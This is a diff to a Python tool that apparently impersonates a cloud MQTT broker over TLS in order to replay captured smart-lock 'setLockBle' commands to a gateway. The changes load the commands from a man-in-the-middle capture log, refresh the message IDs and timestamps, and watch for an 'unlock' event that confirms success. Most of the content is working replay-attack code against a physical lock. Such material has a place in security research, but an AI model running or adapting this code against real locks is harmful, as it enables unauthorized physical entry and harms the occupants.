@@ -1,5 +1,6 @@
 #!/usr/bin/env python3
 import argparse
+import base64
 import json
 import random
 import socket
@@ -46,6 +47,41 @@ CAPTURED_SET_LOCK_BLE = {
     ),
     "clientId": "app:6839a614949c5e2129e1f118",
 }
+
+
+def load_capture_from_log(path, index):
+    query_payloads = []
+    command_payloads = []
+
+    with open(path, "r", encoding="utf-8", errors="replace") as handle:
+        for line in handle:
+            if "payload_text:" not in line:
+                continue
+            text = line.split("payload_text:", 1)[1].strip().rstrip("\x00")
+            if not text.startswith("{"):
+                continue
+            try:
+                data = json.loads(text)
+            except json.JSONDecodeError:
+                continue
+            if data.get("func") == "queryPartsAttr" and "params" in data:
+                query_payloads.append(data)
+            elif data.get("func") == "setLockBle" and data.get("encrypt"):
+                base64.b64decode(data["encrypt"], validate=True)
+                command_payloads.append(data)
+
+    if not command_payloads:
+        raise ValueError(f"no setLockBle command payloads found in {path}")
+
+    command = command_payloads[index]
+    query = query_payloads[-1] if query_payloads else dict(CAPTURED_QUERY_PARTS_ATTR)
+    print(
+        f"loaded capture from {path}: setLockBle index={index} "
+        f"msgId={command.get('msgId')} timestamp={command.get('timestamp')} "
+        f"query_msgId={query.get('msgId')}",
+        flush=True,
+    )
+    return query, command
 
 
 def now():
@@ -157,14 +193,19 @@ def parse_publish(flags, payload):
     return topic, qos, packet_id, text
 
 
-def publish(conn, topic, payload, qos=0, packet_id=1):
+def send_packet(conn, send_lock, packet):
+    with send_lock:
+        conn.sendall(packet)
+
+
+def publish(conn, send_lock, topic, payload, qos=0, packet_id=1):
     body = mqtt_utf8(topic)
     flags = 0
     if qos == 1:
         flags = 0x2
         body += struct.pack("!H", packet_id)
     body += payload
-    conn.sendall(mqtt_packet(3, flags, body))
+    send_packet(conn, send_lock, mqtt_packet(3, flags, body))
 
 
 def json_payload(value):
@@ -214,9 +255,9 @@ def make_report_random_code():
     }
 
 
-def make_replay_payloads(fresh_outer):
-    query = dict(CAPTURED_QUERY_PARTS_ATTR)
-    command = dict(CAPTURED_SET_LOCK_BLE)
+def make_replay_payloads(fresh_outer, captured_query, captured_command):
+    query = dict(captured_query)
+    command = dict(captured_command)
 
     if fresh_outer:
         timestamp = str(int(time.time()))
@@ -230,16 +271,36 @@ def make_replay_payloads(fresh_outer):
     return query, command
 
 
-def send_captured_commands(conn, delay, skip_query, wait_for_query_reply, query_ok_seen, fresh_outer):
-    query, command = make_replay_payloads(fresh_outer)
+def send_captured_commands(
+    conn,
+    delay,
+    skip_query,
+    wait_for_query_reply,
+    query_ok_seen,
+    command_reply_seen,
+    unlock_event_seen,
+    fresh_outer,
+    wait_startup_complete,
+    startup_complete_seen,
+    send_lock,
+    captured_query,
+    captured_command,
+):
+    query, command = make_replay_payloads(fresh_outer, captured_query, captured_command)
 
     time.sleep(delay)
+    if wait_startup_complete:
+        if startup_complete_seen.wait(timeout=45):
+            print(f"[{now()}] observed startup keyListBle c; starting replay", flush=True)
+        else:
+            print(f"[{now()}] startup completion timeout; starting replay anyway", flush=True)
+
     if not skip_query:
         print(
             f"[{now()}] replay -> gateway queryPartsAttr msgId={query['msgId']} timestamp={query['timestamp']}",
             flush=True,
         )
-        publish(conn, CALL_TOPIC, json_payload(query))
+        publish(conn, send_lock, CALL_TOPIC, json_payload(query))
         if wait_for_query_reply:
             if query_ok_seen.wait(timeout=8):
                 print(f"[{now()}] observed queryPartsAttr code=200; sending command", flush=True)
@@ -252,7 +313,14 @@ def send_captured_commands(conn, delay, skip_query, wait_for_query_reply, query_
         f"msgId={command['msgId']} timestamp={command['timestamp']}",
         flush=True,
     )
-    publish(conn, CALL_TOPIC, json_payload(command))
+    publish(conn, send_lock, CALL_TOPIC, json_payload(command))
+    if command_reply_seen.wait(timeout=12):
+        if unlock_event_seen.wait(timeout=8):
+            print(f"[{now()}] observed unlock event after setLockBle", flush=True)
+        else:
+            print(f"[{now()}] setLockBle reply seen, but unlock event timeout", flush=True)
+    else:
+        print(f"[{now()}] setLockBle reply timeout; gateway stayed silent after replay", flush=True)
 
 
 def handle_client(raw_conn, addr, context, args):
@@ -261,7 +329,11 @@ def handle_client(raw_conn, addr, context, args):
     print(f"[{now()}] tls ok cipher={conn.cipher()} version={conn.version()}", flush=True)
     replay_started = False
     query_ok_seen = threading.Event()
+    command_reply_seen = threading.Event()
+    unlock_event_seen = threading.Event()
+    startup_complete_seen = threading.Event()
     random_code_sent = False
+    send_lock = threading.Lock()
 
     while True:
         packet = read_mqtt_packet(conn)
@@ -277,12 +349,12 @@ def handle_client(raw_conn, addr, context, args):
                 f"client_id={client_id} username={username} keepalive={keepalive}",
                 flush=True,
             )
-            conn.sendall(b"\x20\x02\x00\x00")
+            send_packet(conn, send_lock, b"\x20\x02\x00\x00")
         elif packet_type == 8:
             packet_id, topics = parse_subscribe(payload)
             print(f"[{now()}] gateway SUBSCRIBE id={packet_id} topics={topics}", flush=True)
             granted = bytes([qos for _topic, qos in topics])
-            conn.sendall(mqtt_packet(9, 0, struct.pack("!H", packet_id) + granted))
+            send_packet(conn, send_lock, mqtt_packet(9, 0, struct.pack("!H", packet_id) + granted))
             if not replay_started and any(topic == CALL_TOPIC for topic, _qos in topics):
                 replay_started = True
                 threading.Thread(
@@ -293,7 +365,14 @@ def handle_client(raw_conn, addr, context, args):
                         args.skip_query,
                         args.wait_query_reply,
                         query_ok_seen,
+                        command_reply_seen,
+                        unlock_event_seen,
                         args.fresh_outer,
+                        args.wait_startup_complete,
+                        startup_complete_seen,
+                        send_lock,
+                        args.captured_query,
+                        args.captured_command,
                     ),
                     daemon=True,
                 ).start()
@@ -301,6 +380,8 @@ def handle_client(raw_conn, addr, context, args):
             topic, qos, packet_id, text = parse_publish(flags, payload)
             print(f"[{now()}] gateway PUBLISH topic={topic} qos={qos} id={packet_id} payload={text}", flush=True)
             data = parse_json_payload(text)
+            if qos == 1 and packet_id is not None:
+                send_packet(conn, send_lock, mqtt_packet(4, 0, struct.pack("!H", packet_id)))
             if args.respond_random_code and topic.endswith("/encreport") and not random_code_sent:
                 random_code_sent = True
                 response = make_report_random_code()
@@ -309,12 +390,34 @@ def handle_client(raw_conn, addr, context, args):
                     f"timestamp={response['timestamp']}",
                     flush=True,
                 )
-                publish(conn, CALL_TOPIC, json_payload(response))
+                publish(conn, send_lock, CALL_TOPIC, json_payload(response))
             if data and topic == REPLY_TOPIC and data.get("func") == "queryPartsAttr":
                 code = data.get("code")
                 print(f"[{now()}] queryPartsAttr reply code={code}", flush=True)
                 if code == 200:
                     query_ok_seen.set()
+            if data and topic == REPLY_TOPIC and data.get("func") == "setLockBle":
+                print(
+                    f"[{now()}] setLockBle reply code={data.get('code')} "
+                    f"params={data.get('params')}",
+                    flush=True,
+                )
+                command_reply_seen.set()
+            if data and topic == EVENT_TOPIC and data.get("func") == "opeBle":
+                print(
+                    f"[{now()}] opeBle event params={data.get('eventparams')}",
+                    flush=True,
+                )
+                eventparams = data.get("eventparams")
+                if isinstance(eventparams, dict) and eventparams.get("eventCode") == 2:
+                    unlock_event_seen.set()
+            startup_complete = (
+                data
+                and topic == EVENT_TOPIC
+                and data.get("func") == "keyListBle"
+                and isinstance(data.get("eventparams"), dict)
+                and "c" in data["eventparams"]
+            )
             if args.respond_events and data and topic == EVENT_TOPIC and data.get("msgtype") == "event":
                 response = make_event_response(data)
                 print(
@@ -322,12 +425,16 @@ def handle_client(raw_conn, addr, context, args):
                     f"msgId={response.get('msgId')}",
                     flush=True,
                 )
-                publish(conn, CALL_TOPIC, json_payload(response))
-            if qos == 1 and packet_id is not None:
-                conn.sendall(mqtt_packet(4, 0, struct.pack("!H", packet_id)))
+                publish(conn, send_lock, CALL_TOPIC, json_payload(response))
+            if (
+                startup_complete
+            ):
+                print(f"[{now()}] observed startup keyListBle c", flush=True)
+                startup_complete_seen.set()
         elif packet_type == 12:
             print(f"[{now()}] gateway PINGREQ", flush=True)
-            conn.sendall(mqtt_packet(13, 0))
+            send_packet(conn, send_lock, mqtt_packet(13, 0))
+            print(f"[{now()}] replay -> gateway PINGRESP", flush=True)
         elif packet_type == 14:
             print(f"[{now()}] gateway DISCONNECT", flush=True)
             return
@@ -344,7 +451,19 @@ def main():
     parser.add_argument("--delay", type=float, default=3.0)
     parser.add_argument("--skip-query", action="store_true")
     parser.add_argument("--fresh-outer", action="store_true", help="replace only outer msgId/timestamp, keep old encrypt")
+    parser.add_argument("--mitm-log", help="load captured queryPartsAttr/setLockBle payloads from tls_mqtt_probe log")
+    parser.add_argument(
+        "--capture-index",
+        type=int,
+        default=-1,
+        help="setLockBle command index from --mitm-log, Python-style; default -1 means latest",
+    )
     parser.add_argument("--wait-query-reply", action="store_true", help="wait for queryPartsAttr response before setLockBle")
+    parser.add_argument(
+        "--wait-startup-complete",
+        action="store_true",
+        help="wait until gateway publishes startup keyListBle event with c before replay",
+    )
     parser.add_argument(
         "--respond-events",
         action="store_true",
@@ -356,6 +475,11 @@ def main():
         help="send cloud-like reportRandomCode after first gateway encreport",
     )
     args = parser.parse_args()
+    if args.mitm_log:
+        args.captured_query, args.captured_command = load_capture_from_log(args.mitm_log, args.capture_index)
+    else:
+        args.captured_query = CAPTURED_QUERY_PARTS_ATTR
+        args.captured_command = CAPTURED_SET_LOCK_BLE
 
     context = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
     context.load_cert_chain(args.cert, args.key)
